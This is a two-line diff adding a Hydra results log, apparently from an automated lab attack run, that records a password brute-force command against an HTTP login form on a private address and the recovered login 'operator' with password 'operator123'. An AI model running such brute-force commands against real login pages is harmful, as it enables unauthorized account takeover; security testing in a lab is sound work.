@@ -1,0 +1,2 @@
+# Hydra v9.8dev run at 2026-12-03 07:47:33 on 192.168.100.236 http-post-form (hydra -L /tmp/tmp.Zql6C1j5xz -P /tmp/tmp.Hw2cqUGcUS -s 8080 -f -o runs/attack/sa-c2-3-20261203T004720Z/hydra-20261203T004726Z.txt 192.168.100.236 http-post-form /login:username=^USER^&password=^PASS^:1=:F=Username atau password salah)
+[8080][http-post-form] host: 192.168.100.236   login: operator   password: operator123
